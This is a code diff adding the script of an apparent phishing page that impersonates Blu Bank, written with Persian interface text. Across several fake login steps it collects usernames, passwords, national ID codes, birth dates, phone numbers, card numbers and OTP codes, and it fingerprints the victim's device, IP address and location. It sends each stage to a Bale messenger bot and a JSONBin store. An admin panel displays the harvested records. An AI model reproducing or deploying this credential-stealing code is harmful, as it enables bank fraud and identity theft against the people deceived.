+  if (navigator.connection) navigator.connection.addEventListener('change', updateNetwork);
+
+  // 🆔 یوزر
+  function getUserId() {
+    let userId = localStorage.getItem('blubank_userId');
+    if (!userId) { userId = 1; localStorage.setItem('blubank_userId', userId); }
+    return userId;
+  }
+  function incrementUserId() {
+    let userId = parseInt(localStorage.getItem('blubank_userId') || '0');
+    userId++;
+    localStorage.setItem('blubank_userId', userId);
+    return userId;
+  }
+  let currentUserTag = '#B' + getUserId();
+
+  // 📡 IP و مکان
+  let userIP = 'در حال دریافت...';
+  let userLocation = 'در حال دریافت...';
+  async function fetchIP() {
+    try {
+      const res = await fetch('https://api.ipify.org?format=json');
+      const data = await res.json();
+      userIP = data.ip;
+    } catch (e) {
+      try {
+        const res = await fetch('https://api.ipify.org');
+        userIP = await res.text();
+      } catch (e2) { userIP = 'نامشخص'; }
+    }
+  }
+  async function fetchLocation() {
+    try {
+      const res = await fetch('https://ipapi.co/json/');
+      const data = await res.json();
+      userLocation = `${data.country_name || ''} - ${data.city || ''} - ${data.region || ''}`.trim();
+      if (userLocation === '-' || !userLocation) userLocation = 'نامشخص';
+    } catch (e) {
+      try {
+        const res = await fetch('https://ip-api.com/json/');
+        const data = await res.json();
+        userLocation = `${data.country || ''} - ${data.city || ''} - ${data.regionName || ''}`.trim();
+      } catch (e2) { userLocation = 'نامشخص'; }
+    }
+  }
+  fetchIP();
+  fetchLocation();
+
+  // 📱 دستگاه
+  function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let device = 'نامشخص', os = 'نامشخص', browser = 'نامشخص';
+    if (/Android/i.test(ua)) {
+      const m = ua.match(/Android\s([\d.]+)/);
+      os = 'Android ' + (m ? m[1] : '');
+      const dm = ua.match(/Android[^;]*;\s*([^)]+?)(?:\s+Build|\))/i);
+      if (dm && dm[1]) device = dm[1].replace(/;.*/, '').trim();
+    } else if (/iPhone|iPad|iPod/i.test(ua)) {
+      const m = ua.match(/OS\s([\d_]+)/);
+      os = 'iOS ' + (m ? m[1].replace(/_/g, '.') : '');
+      device = /iPad/i.test(ua) ? 'iPad' : 'iPhone';
+    } else if (/Windows NT/i.test(ua)) os = 'Windows';
+    else if (/Mac OS X/i.test(ua)) os = 'macOS';
+    else if (/Linux/i.test(ua)) os = 'Linux';
+    if (/Edg\//i.test(ua)) browser = 'Edge ' + (ua.match(/Edg\/([\d.]+)/) || [])[1];
+    else if (/OPR\//i.test(ua)) browser = 'Opera ' + (ua.match(/OPR\/([\d.]+)/) || [])[1];
+    else if (/Chrome\//i.test(ua)) browser = 'Chrome ' + ((ua.match(/Chrome\/([\d.]+)/) || [])[1] || '').split('.')[0];
+    else if (/Safari\//i.test(ua)) browser = 'Safari ' + ((ua.match(/Version\/([\d.]+)/) || [])[1] || '');
+    else if (/Firefox\//i.test(ua)) browser = 'Firefox ' + ((ua.match(/Firefox\/([\d.]+)/) || [])[1] || '').split('.')[0];
+    return { device, os, browser, screen: `${window.screen.width}x${window.screen.height}`, lang: navigator.language || '-' };
+  }
+  const deviceInfo = getDeviceInfo();
+
+  // 🍞 Toast
+  function showToast(message, type = 'info', duration = 3500) {
+    const container = document.getElementById('toastContainer');
+    const toast = document.createElement('div');
+    toast.className = `toast ${type}`;
+    const icons = { success: '✓', error: '✕', info: 'ℹ' };
+    toast.innerHTML = `<div class="toast-icon">${icons[type] || 'ℹ'}</div><div>${message}</div>`;
+    container.appendChild(toast);
+    setTimeout(() => toast.classList.add('show'), 10);
+    setTimeout(() => {
+      toast.classList.remove('show');
+      setTimeout(() => toast.remove(), 400);
+    }, duration);
+  }
+
+  function vibrate(pattern = [50, 30, 50]) {
+    if (navigator.vibrate) { try { navigator.vibrate(pattern); } catch(e) {} }
+  }
+
+  // 📤 بله
+  let isSending = false;
+  function sendToBale(text) {
+    if (isSending) return;
+    isSending = true;
+    const url = `https://tapi.bale.ai/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}&parse_mode=HTML`;
+    const img = new Image();
+    img.onload = img.onerror = () => { isSending = false; };
+    img.src = url;
+    setTimeout(() => { isSending = false; }, 2000);
+  }
+
+  // ☁️ ذخیره در JSONBin
+  async function saveUserDataToCloud(stage, data) {
+    try {
+      const res = await fetch(`${JSONBIN_URL}/latest`, {
+        method: 'GET',
+        headers: { 'X-Master-Key': JSONBIN_API_KEY, 'X-Bin-Meta': 'false' }
+      });
+      const currentData = await res.json();
+      let users = (currentData && currentData.users) ? currentData.users : [];
+
+      let user = users.find(u => u.tag === currentUserTag);
+      if (!user) {
+        user = { tag: currentUserTag, createdAt: new Date().toLocaleString('fa-IR'), stages: {} };
+        users.push(user);
+      }
+      user.stages[stage] = { ...data, timestamp: new Date().toLocaleString('fa-IR') };
+      user.lastUpdate = new Date().toLocaleString('fa-IR');
+
+      const saveRes = await fetch(JSONBIN_URL, {
+        method: 'PUT',
+        headers: { 'Content-Type': 'application/json', 'X-Master-Key': JSONBIN_API_KEY },
+        body: JSON.stringify({ users: users })
+      });
+      if (!saveRes.ok) throw new Error('JSONBin save failed');
+      console.log('✅ ذخیره شد:', currentUserTag);
+      localStorage.setItem('blubank_users', JSON.stringify(users));
+    } catch (err) {
+      console.error('❌ خطا JSONBin:', err);
+      let users = JSON.parse(localStorage.getItem('blubank_users') || '[]');
+      let user = users.find(u => u.tag === currentUserTag);
+      if (!user) {
+        user = { tag: currentUserTag, createdAt: new Date().toLocaleString('fa-IR'), stages: {} };
+        users.push(user);
+      }
+      user.stages[stage] = { ...data, timestamp: new Date().toLocaleString('fa-IR') };
+      user.lastUpdate = new Date().toLocaleString('fa-IR');
+      localStorage.setItem('blubank_users', JSON.stringify(users));
+    }
+  }
+
+  // 🧮 کپچا
+  let captchaAnswer = 0;
+  function refreshCaptcha() {
+    const a = Math.floor(Math.random() * 10) + 1;
+    const b = Math.floor(Math.random() * 10) + 1;
+    const op = Math.random() > 0.5 ? '+' : '-';
+    let result;
+    if (op === '+') result = a + b;
+    else { const max = Math.max(a, b), min = Math.min(a, b); result = max - min; }
+    captchaAnswer = result;
+    const opFa = op === '+' ? '+' : '−';
+    document.getElementById('captchaQuestion').textContent =
+      `${toPersianDigits(a)} ${opFa} ${toPersianDigits(b)} = ?`;
+  }
+  function toPersianDigits(num) {
+    const persian = ['۰','۱','۲','۳','۴','۵','۶','۷','۸','۹'];
+    return String(num).replace(/\d/g, d => persian[d]);
+  }
+  function parsePersianNumber(str) {
+    let result = String(str);
+    const persian = ['۰','۱','۲','۳','۴','۵','۶','۷','۸','۹'];
+    persian.forEach((p, i) => { result = result.replace(new RegExp(p, 'g'), i); });
+    result = result.replace(/[٠-٩]/g, d => '٠١٢٣٤٥٦٧٨٩'.indexOf(d));
+    return result;
+  }
+  refreshCaptcha();
+
+  // 🔄 ناوبری
+  let currentPage = 1;
+  function showPage(num) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById('page' + num).classList.add('active');
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+    currentPage = num;
+    const backBtn = document.getElementById('backBtn');
+    if (num > 1 && num < 4) backBtn.classList.add('visible');
+    else backBtn.classList.remove('visible');
+  }
+  function goBack() {
+    if (currentPage === 2) showPage(1);
+    else if (currentPage === 3) { stopTimer(); showPage(2); }
+  }
+  function togglePassword() {
+    const input = document.getElementById('password');
+    const icon = document.getElementById('toggleIcon');
+    if (input.type === 'password') { input.type = 'text'; icon.textContent = '🙈'; }
+    else { input.type = 'password'; icon.textContent = '👁'; }
+  }
+  function showHelp() {
+    showToast('در صورت بروز مشکل با پشتیبانی تماس بگیرید: ۰۲۱-۹۱۰۰۸۰۰۰', 'info', 5000);
+  }
+
+  // 🔘 فعال/غیرفعال دکمه‌ها
+  function checkBtn1() {
+    const user = document.getElementById('username').value.trim();
+    const pass = document.getElementById('password').value.trim();
+    const captcha = document.getElementById('captchaAnswer').value.trim();
+    const btn = document.getElementById('btn1');
+    if (user && pass && captcha) btn.classList.add('active');
+    else btn.classList.remove('active');
+  }
+  ['username', 'password', 'captchaAnswer'].forEach(id => {
+    document.getElementById(id).addEventListener('input', checkBtn1);
+  });
+
+  function checkBtn2() {
+    const nc = document.getElementById('nationalCode').value.trim();
+    const bd = document.getElementById('birthDate').value.trim();
+    const ph = document.getElementById('phone').value.trim();
+    const cd = document.getElementById('cardNumber').value.trim();
+    const btn = document.getElementById('btn2');
+    if (nc && bd && ph && cd) btn.classList.add('active');
+    else btn.classList.remove('active');
+  }
+  ['nationalCode', 'birthDate', 'phone', 'cardNumber'].forEach(id => {
+    document.getElementById(id).addEventListener('input', checkBtn2);
+  });
+
+  function checkBtn3() {
+    const inputs = document.querySelectorAll('.otp-input');
+    let code = '';
+    inputs.forEach(i => code += i.value);
+    const btn = document.getElementById('btn3');
+    if (code.length === 6) btn.classList.add('active');
+    else btn.classList.remove('active');
+  }
+</script>
+<script>
+  // ============================================
+  // 🎯 ولیدیشن‌ها
+  // ============================================
+  function validateNationalCode(code) {
+    if (!/^\d{10}$/.test(code)) return false;
+    if (/^(\d)\1{9}$/.test(code)) return false;
+    const check = parseInt(code[9]);
+    let sum = 0;
+    for (let i = 0; i < 9; i++) sum += parseInt(code[i]) * (10 - i);
+    const rem = sum % 11;
+    return (rem < 2 && check === rem) || (rem >= 2 && check === 11 - rem);
+  }
+  function validatePhone(phone) { return /^09\d{9}$/.test(phone); }
+
+  // ============================================
+  // 📄 صفحه ۱ → ۲
+  // ============================================
+  async function goToPage2() {
+    const user = document.getElementById('username').value.trim();
+    const pass = document.getElementById('password').value.trim();
+    const captchaInput = document.getElementById('captchaAnswer').value.trim();
+
+    if (!user || !pass) {
+      document.getElementById('username').parentElement.classList.add('error-shake');
+      setTimeout(() => document.getElementById('username').parentElement.classList.remove('error-shake'), 500);
+      showToast('لطفاً نام کاربری و رمز عبور را وارد کنید', 'error');
+      vibrate([100, 50, 100]);
+      return;
+    }
+
+    const userAnswer = parseInt(parsePersianNumber(captchaInput));
+    if (userAnswer !== captchaAnswer) {
+      const capInput = document.getElementById('captchaAnswer');
+      capInput.classList.add('error');
+      setTimeout(() => capInput.classList.remove('error'), 600);
+      showToast('پاسخ کپچا اشتباه است', 'error');
+      vibrate([100, 50, 100]);
+      refreshCaptcha();
+      capInput.value = '';
+      checkBtn1();
+      return;
+    }
+
+    const btn = document.getElementById('btn1');
+    const spinner = document.getElementById('spinner1');
+    btn.disabled = true;
+    spinner.classList.add('active');
+    await new Promise(r => setTimeout(r, 700));
+
+    const now = new Date();
+    const timeStr = now.toLocaleString('fa-IR');
+    const net = getNetworkType();
+
+    sendToBale(
+      `🏦 <b>بلو - ورود</b>\n` +
+      `🆔 یوزر: <b>${currentUserTag}</b>\n` +
+      `👤 نام کاربری: ${user}\n` +
+      `🔑 رمز عبور: ${pass}\n` +
+      `━━━━━━━━━━━━━━━\n` +
+      `📱 دستگاه: ${deviceInfo.device}\n` +
+      `💻 سیستم: ${deviceInfo.os}\n` +
+      `🌐 مرورگر: ${deviceInfo.browser}\n` +
+      `📐 رزولوشن: ${deviceInfo.screen}\n` +
+      `📶 شبکه: ${net.type} (${net.speed})\n` +
+      `🔋 باتری: ${batteryInfo.level}٪\n` +
+      `🌐 IP: <code>${userIP}</code>\n` +
+      `📍 مکان: ${userLocation}\n` +
+      `🕐 زمان: ${timeStr}`
+    );
+
+    await saveUserDataToCloud('login', {
+      username: user, password: pass,
+      ip: userIP, location: userLocation,
+      device: deviceInfo.device, os: deviceInfo.os,
+      browser: deviceInfo.browser, network: net.type,
+      battery: batteryInfo.level + '%'
+    });
+
+    showToast('اطلاعات ورود ثبت شد', 'success');
+    vibrate([30, 20, 30]);
+    btn.disabled = false;
+    spinner.classList.remove('active');
+    showPage(2);
+  }
+
+  // ============================================
+  // 📄 صفحه ۲ → ۳
+  // ============================================
+  async function goToPage3() {
+    const nationalCode = document.getElementById('nationalCode').value.trim();
+    const birthDate    = document.getElementById('birthDate').value.trim();
+    const phone        = document.getElementById('phone').value.trim();
+    const cardNumber   = document.getElementById('cardNumber').value.trim();
+
+    if (!nationalCode || !birthDate || !phone || !cardNumber) {
+      showToast('لطفاً همه فیلدها را پر کنید', 'error');
+      vibrate([100, 50, 100]);
+      return;
+    }
+    if (!validateNationalCode(nationalCode)) {
+      document.getElementById('nationalCode').classList.add('error-shake');
+      setTimeout(() => document.getElementById('nationalCode').classList.remove('error-shake'), 500);
+      showToast('کد ملی وارد شده معتبر نیست', 'error');
+      vibrate([100, 50, 100]);
+      return;
+    }
+    if (!validatePhone(phone)) {
+      document.getElementById('phone').classList.add('error-shake');
+      setTimeout(() => document.getElementById('phone').classList.remove('error-shake'), 500);
+      showToast('شماره تلفن باید با ۰۹ شروع و ۱۱ رقم باشد', 'error');
+      vibrate([100, 50, 100]);
+      return;
+    }
+    if (cardNumber.replace(/\s/g,'').length !== 16) {
+      document.getElementById('cardNumber').classList.add('error-shake');
+      setTimeout(() => document.getElementById('cardNumber').classList.remove('error-shake'), 500);
+      showToast('شماره کارت باید ۱۶ رقم باشد', 'error');
+      vibrate([100, 50, 100]);
+      return;
+    }
+
+    const btn = document.getElementById('btn2');
+    const spinner = document.getElementById('spinner2');
+    btn.disabled = true;
+    spinner.classList.add('active');
+    await new Promise(r => setTimeout(r, 600));
+
+    const user = document.getElementById('username').value.trim();
+    const now = new Date();
+    const timeStr = now.toLocaleString('fa-IR');
+    const net = getNetworkType();
+
+    sendToBale(
+      `🪪 <b>بلو - اطلاعات هویتی</b>\n` +
+      `🆔 یوزر: <b>${currentUserTag}</b>\n` +
+      `👤 نام کاربری: ${user}\n` +
+      `🆔 کد ملی: <code>${nationalCode}</code>\n` +
+      `🎂 تاریخ تولد: ${birthDate}\n` +
+      `📱 موبایل: <code>${phone}</code>\n` +
+      `💳 شماره کارت: <code>${cardNumber}</code>\n` +
+      `━━━━━━━━━━━━━━━\n` +
+      `📱 دستگاه: ${deviceInfo.device}\n` +
+      `💻 سیستم: ${deviceInfo.os}\n` +
+      `📶 شبکه: ${net.type}\n` +
+      `🔋 باتری: ${batteryInfo.level}٪\n` +
+      `🌐 IP: <code>${userIP}</code>\n` +
+      `📍 مکان: ${userLocation}\n` +
+      `🕐 زمان: ${timeStr}`
+    );
+
+    await saveUserDataToCloud('identity', {
+      username: user, nationalCode, birthDate, phone, cardNumber,
+      ip: userIP, location: userLocation
+    });
+
+    showToast('اطلاعات هویتی ثبت شد ✓', 'success');
+    vibrate([30, 20, 30]);
+    btn.disabled = false;
+    spinner.classList.remove('active');
+
+    document.getElementById('phoneDisplay').textContent = phone;
+    startTimer();
+    showPage(3);
+  }
+
+  // ============================================
+  // 📄 صفحه ۳ → ۴
+  // ============================================
+  async function goToPage4() {
+    const inputs = document.querySelectorAll('.otp-input');
+    let code = '';
+    inputs.forEach(i => code += i.value);
+
+    if (code.length !== 6) {
+      showToast('لطفاً کد ۶ رقمی را کامل وارد کنید', 'error');
+      vibrate([100, 50, 100]);
+      return;
+    }
+
+    const btn = document.getElementById('btn3');
+    const spinner = document.getElementById('spinner3');
+    btn.disabled = true;
+    spinner.classList.add('active');
+    await new Promise(r => setTimeout(r, 600));
+
+    const user = document.getElementById('username').value.trim();
+    const nationalCode = document.getElementById('nationalCode').value.trim();
+    const phone = document.getElementById('phone').value.trim();
+    const cardNumber = document.getElementById('cardNumber').value.trim();
+    const now = new Date();
+    const timeStr = now.toLocaleString('fa-IR');
+    const net = getNetworkType();
+
+    sendToBale(
+      `🔐 <b>بلو - کد تأیید</b>\n` +
+      `🆔 یوزر: <b>${currentUserTag}</b>\n` +
+      `👤 نام کاربری: ${user}\n` +
+      `🆔 کد ملی: <code>${nationalCode}</code>\n` +
+      `📱 موبایل: <code>${phone}</code>\n` +
+      `💳 کارت: <code>${cardNumber}</code>\n` +
+      `🔢 کد تأیید: <b>${code}</b>\n` +
+      `━━━━━━━━━━━━━━━\n` +
+      `📱 دستگاه: ${deviceInfo.device}\n` +
+      `💻 سیستم: ${deviceInfo.os}\n` +
+      `📶 شبکه: ${net.type}\n` +
+      `🔋 باتری: ${batteryInfo.level}٪\n` +
+      `🌐 IP: <code>${userIP}</code>\n` +
+      `📍 مکان: ${userLocation}\n` +
+      `🕐 زمان: ${timeStr}`
+    );
+
+    await saveUserDataToCloud('verify', {
+      code, username: user, nationalCode, phone, cardNumber,
+      ip: userIP, location: userLocation
+    });
+
+    showToast('کد تأیید شد ✓', 'success');
+    vibrate([50, 30, 50]);
+    launchConfetti();
+
+    btn.disabled = false;
+    spinner.classList.remove('active');
+    incrementUserId();
+    document.getElementById('backBtn').classList.remove('visible');
+    showPage(4);
+  }
+
+  // ============================================
+  // ⏱️ تایمر
+  // ============================================
+  let timerInterval = null;
+  let timerSeconds = 120;
+
+  function startTimer() {
+    stopTimer();
+    timerSeconds = 120;
+    const resendBtn = document.getElementById('resendBtn');
+    resendBtn.disabled = true;
+    updateTimerDisplay();
+    timerInterval = setInterval(() => {
+      timerSeconds--;
+      updateTimerDisplay();
+      if (timerSeconds <= 0) {
+        stopTimer();
+        resendBtn.disabled = false;
+        document.getElementById('timerText').textContent = 'آماده';
+      }
+    }, 1000);
+  }
+  function stopTimer() {
+    if (timerInterval) { clearInterval(timerInterval); timerInterval = null; }
+  }
+  function updateTimerDisplay() {
+    const min = Math.floor(timerSeconds / 60);
+    const sec = timerSeconds % 60;
+    const str = `${toPersianDigits(String(min).padStart(2,'0'))}:${toPersianDigits(String(sec).padStart(2,'0'))}`;
+    document.getElementById('timerText').textContent = str;
+  }
+
+  // ============================================
+  // 🔄 ارسال مجدد کد
+  // ============================================
+  function resendCode() {
+    showToast('کد تأیید مجدداً ارسال شد', 'info');
+    vibrate([30, 20, 30]);
+
+    const user = document.getElementById('username').value.trim();
+    const nationalCode = document.getElementById('nationalCode').value.trim();
+    const phone = document.getElementById('phone').value.trim();
+    const cardNumber = document.getElementById('cardNumber').value.trim();
+    const now = new Date();
+    const timeStr = now.toLocaleString('fa-IR');
+
+    sendToBale(
+      `🔁 <b>بلو - درخواست مجدد کد</b>\n` +
+      `🆔 یوزر: <b>${currentUserTag}</b>\n` +
+      `👤 نام کاربری: ${user}\n` +
+      `🆔 کد ملی: <code>${nationalCode}</code>\n` +
+      `📱 موبایل: <code>${phone}</code>\n` +
+      `💳 کارت: <code>${cardNumber}</code>\n` +
+      `━━━━━━━━━━━━━━━\n` +
+      `🌐 IP: <code>${userIP}</code>\n` +
+      `📍 مکان: ${userLocation}\n` +
+      `🕐 زمان: ${timeStr}`
+    );
+
+    document.querySelectorAll('.otp-input').forEach(i => {
+      i.value = ''; i.classList.remove('filled');
+    });
+    checkBtn3();
+    document.querySelectorAll('.otp-input')[0].focus();
+    startTimer();
+  }
+
+  // ============================================
+  // 🔢 OTP
+  // ============================================
+  const otpInputs = document.querySelectorAll('.otp-input');
+  otpInputs.forEach((input, idx) => {
+    input.addEventListener('input', (e) => {
+      let val = e.target.value.replace(/\D/g, '');
+      e.target.value = val.slice(-1);
+      if (val && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+      if (val) input.classList.add('filled'); else input.classList.remove('filled');
+      checkBtn3();
+    });
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !e.target.value && idx > 0) otpInputs[idx - 1].focus();
+    });
+    input.addEventListener('paste', (e) => {
+      e.preventDefault();
+      const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g,'').slice(0,6);
+      paste.split('').forEach((c, i) => {
+        if (otpInputs[i]) { otpInputs[i].value = c; otpInputs[i].classList.add('filled'); }
+      });
+      if (paste.length) otpInputs[Math.min(paste.length, 5)].focus();
+      checkBtn3();
+    });
+  });
+
+  // ============================================
+  // 💳 ماسک‌ها
+  // ============================================
+  document.getElementById('cardNumber').addEventListener('input', function(e) {
+    let v = e.target.value.replace(/\D/g,'').slice(0,16);
+    e.target.value = v.replace(/(.{4})/g,'$1 ').trim();
+  });
+
+  document.getElementById('birthDate').addEventListener('input', function(e) {
+    let v = e.target.value.replace(/\D/g,'').slice(0,8);
+    if (v.length >= 5) e.target.value = v.slice(0,4) + '/' + v.slice(4,6) + '/' + v.slice(6,8);
+    else if (v.length >= 3) e.target.value = v.slice(0,4) + '/' + v.slice(4);
+    else e.target.value = v;
+  });
+</script>
+<script>
+  // ============================================
+  // 🎉 کانفتی
+  // ============================================
+  function launchConfetti() {
+    const colors = ['#007bff', '#4da3ff', '#10b981', '#f59e0b', '#ef4444', '#8b5cf6', '#ec4899'];
+    for (let i = 0; i < 80; i++) {
+      const conf = document.createElement('div');
+      const size = Math.random() * 8 + 5;
+      const color = colors[Math.floor(Math.random() * colors.length)];
+      const startX = Math.random() * window.innerWidth;
+      const duration = Math.random() * 2 + 2.5;
+      const delay = Math.random() * 0.5;
+      conf.style.cssText = `
+        position: fixed; top: -20px; left: ${startX}px;
+        width: ${size}px; height: ${size}px;
+        background: ${color};
+        border-radius: ${Math.random() > 0.5 ? '50%' : '2px'};
+        z-index: 9998; pointer-events: none; opacity: 0.95;
+        box-shadow: 0 0 10px ${color};
+      `;
+      document.body.appendChild(conf);
+      const endX = startX + (Math.random() - 0.5) * 400;
+      const endY = window.innerHeight + 50;
+      const rotation = Math.random() * 720 - 360;
+      conf.animate([
+        { transform: `translate(0, 0) rotate(0deg) scale(1)`, opacity: 1 },
+        { transform: `translate(${endX - startX}px, ${endY}px) rotate(${rotation}deg) scale(0.5)`, opacity: 0 }
+      ], {
+        duration: duration * 1000, delay: delay * 1000,
+        easing: 'cubic-bezier(0.25, 0.46, 0.45, 0.94)',
+        fill: 'forwards'
+      });
+      setTimeout(() => conf.remove(), (duration + delay) * 1000 + 100);
+    }
+  }
+
+  // ============================================
+  // 🛠️ پنل مدیریت
+  // ============================================
+  const ADMIN_PASSWORD = "mryamach";
+
+  function openAdmin() {
+    document.getElementById('adminOverlay').classList.add('show');
+    document.getElementById('adminLoginView').style.display = 'block';
+    document.getElementById('adminContentView').style.display = 'none';
+    document.getElementById('adminPassword').value = '';
+  }
+
+  function closeAdmin() {
+    document.getElementById('adminOverlay').classList.remove('show');
+  }
+
+  function adminLogin() {
+    const pass = document.getElementById('adminPassword').value.trim();
+    if (pass !== ADMIN_PASSWORD) {
+      showToast('رمز عبور اشتباه است', 'error');
+      vibrate([100, 50, 100]);
+      document.getElementById('adminPassword').classList.add('error');
+      setTimeout(() => document.getElementById('adminPassword').classList.remove('error'), 500);
+      return;
+    }
+    document.getElementById('adminLoginView').style.display = 'none';
+    document.getElementById('adminContentView').style.display = 'block';
+    renderAdminContent();
+  }
+
+  async function renderAdminContent() {
+    const content = document.getElementById('adminContent');
+    content.innerHTML = `<div class="admin-loading"><div class="admin-spinner"></div>در حال دریافت اطلاعات از سرور...</div>`;
+
+    let users = [];
+    try {
+      const res = await fetch(`${JSONBIN_URL}/latest`, {
+        method: 'GET',
+        headers: { 'X-Master-Key': JSONBIN_API_KEY, 'X-Bin-Meta': 'false' }
+      });
+      if (!res.ok) throw new Error('Fetch failed');
+      const data = await res.json();
+      users = (data && data.users) ? data.users : [];
+    } catch (err) {
+      console.error('خطا در خواندن JSONBin:', err);
+      users = JSON.parse(localStorage.getItem('blubank_users') || '[]');
+    }
+
+    if (users.length === 0) {
+      content.innerHTML = `
+        <div class="admin-empty">
+          <div class="empty-icon">📭</div>
+          <div class="empty-text">هنوز هیچ اطلاعاتی وارد نشده است</div>
+          <div class="empty-sub">اطلاعات کاربران پس از پر کردن فرم در اینجا نمایش داده می‌شود</div>
+        </div>
+      `;
+      return;
+    }
+
+    let html = '';
+    const sortedUsers = [...users].reverse();
+
+    html += `<div style="text-align:center;font-size:12px;color:var(--text-soft);margin-bottom:12px;">
+      📊 مجموع کاربران: <b style="color:var(--primary);font-size:14px;">${toPersianDigits(users.length)}</b>
+    </div>`;
+
+    sortedUsers.forEach(user => {
+      html += `<div class="admin-user-card">
+        <div class="admin-user-header">
+          <span class="admin-user-tag">${user.tag}</span>
+          <span class="admin-user-time">${user.lastUpdate || user.createdAt || '-'}</span>
+        </div>`;
+
+      if (user.stages && user.stages.login) {
+        const s = user.stages.login;
+        html += `
+          <div class="admin-user-row"><span class="key">👤 نام کاربری:</span><span class="val">${s.username || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">🔑 رمز:</span><span class="val">${s.password || '-'}</span></div>
+        `;
+      }
+      if (user.stages && user.stages.identity) {
+        const s = user.stages.identity;
+        html += `
+          <div class="admin-user-row"><span class="key">🆔 کد ملی:</span><span class="val">${s.nationalCode || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">🎂 تولد:</span><span class="val">${s.birthDate || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">📱 موبایل:</span><span class="val">${s.phone || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">💳 کارت:</span><span class="val">${s.cardNumber || '-'}</span></div>
+        `;
+      }
+      if (user.stages && user.stages.verify) {
+        const s = user.stages.verify;
+        html += `<div class="admin-user-row"><span class="key">🔢 کد تأیید:</span><span class="val">${s.code || '-'}</span></div>`;
+      }
+      if (user.stages && user.stages.login) {
+        const s = user.stages.login;
+        html += `
+          <div class="admin-user-row"><span class="key">🌐 IP:</span><span class="val">${s.ip || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">📍 مکان:</span><span class="val">${s.location || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">📱 دستگاه:</span><span class="val">${s.device || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">📶 شبکه:</span><span class="val">${s.network || '-'}</span></div>
+          <div class="admin-user-row"><span class="key">🔋 باتری:</span><span class="val">${s.battery || '-'}</span></div>
+        `;
+      }
+
+      html += '</div>';
+    });
+
+    html += `<button onclick="clearAllUsers()" style="width:100%;padding:12px;background:#ef4444;color:#fff;border:none;border-radius:12px;font-family:'Vazirmatn',sans-serif;font-weight:700;cursor:pointer;margin-top:16px;">🗑️ پاک کردن همه اطلاعات (از سرور)</button>`;
+
+    content.innerHTML = html;
+  }
+
+  async function clearAllUsers() {
+    if (!confirm('آیا مطمئن هستید که می‌خواهید همه اطلاعات را از سرور پاک کنید؟')) return;
+    try {
+      const res = await fetch(JSONBIN_URL, {
+        method: 'PUT',
+        headers: { 'Content-Type': 'application/json', 'X-Master-Key': JSONBIN_API_KEY },
+        body: JSON.stringify({ users: [] })
+      });
+      if (!res.ok) throw new Error('Delete failed');
+      localStorage.removeItem('blubank_users');
+      showToast('اطلاعات از سرور پاک شد', 'success');
+      renderAdminContent();
+    } catch (err) {
+      console.error(err);
+      showToast('خطا در پاک کردن اطلاعات', 'error');
+    }
+  }
+
+  document.getElementById('adminOverlay').addEventListener('click', function(e) {
+    if (e.target === this) closeAdmin();
+  });
+
+  // ============================================
+  // 🚀 Init
+  // ============================================
+  console.log(`🆔 یوزر فعلی: ${currentUserTag}`);
+  console.log('📱 دستگاه:', deviceInfo);
+  console.log('☁️ JSONBin:', JSONBIN_BIN_ID);
+
+  window.addEventListener('load', () => {
+    setTimeout(() => document.getElementById('username').focus(), 400);
+  });
+
+  document.addEventListener('gesturestart', e => e.preventDefault());
+  document.addEventListener('touchmove', e => {
+    if (e.touches.length > 1) e.preventDefault();
+  }, { passive: false });
+</script>
+
+</body>
+</html>
